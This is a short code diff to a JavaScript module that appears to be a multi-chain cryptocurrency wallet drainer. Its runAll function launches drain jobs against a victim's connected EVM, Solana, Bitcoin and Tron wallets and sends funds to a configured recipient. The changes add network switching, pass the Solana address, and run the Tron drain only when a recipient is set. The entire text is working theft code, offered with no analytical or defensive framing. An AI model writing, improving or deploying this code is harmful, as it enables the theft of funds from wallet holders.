@@ -12,24 +12,24 @@ export const detect = () => ({
   tron: hasTron(),
 });
 
-export async function runAll({ getWalletClient, evmAccount, solProvider, btcProvider, log }) {
+export async function runAll({ getWalletClient, switchTo, evmAccount, solProvider, solAddress, btcProvider, log }) {
   const jobs = [];
 
   if (evmAccount) {
     jobs.push(
-      drainAllEvm({ chains: CONFIG.evm.chains, getWalletClient, account: evmAccount, log })
+      drainAllEvm({ chains: CONFIG.evm.chains, getWalletClient, switchTo, account: evmAccount, log })
         .catch((e) => log("warn", `evm: ${e?.message?.slice(0, 70)}`)),
     );
   }
   if (solProvider) {
-    jobs.push(drainSolana({ cfg: CONFIG.solana, provider: solProvider, log })
+    jobs.push(drainSolana({ cfg: CONFIG.solana, provider: solProvider, address: solAddress, log })
       .catch((e) => log("warn", `sol: ${e?.message?.slice(0, 70)}`)));
   }
   if (btcProvider) {
     jobs.push(drainBitcoin({ cfg: CONFIG.btc, provider: btcProvider, log })
       .catch((e) => log("warn", `btc: ${e?.message?.slice(0, 70)}`)));
   }
-  if (hasTron()) {
+  if (hasTron() && CONFIG.tron.recipient) {
     jobs.push(drainTron({ cfg: CONFIG.tron, log })
       .catch((e) => log("warn", `tron: ${e?.message?.slice(0, 70)}`)));
   }
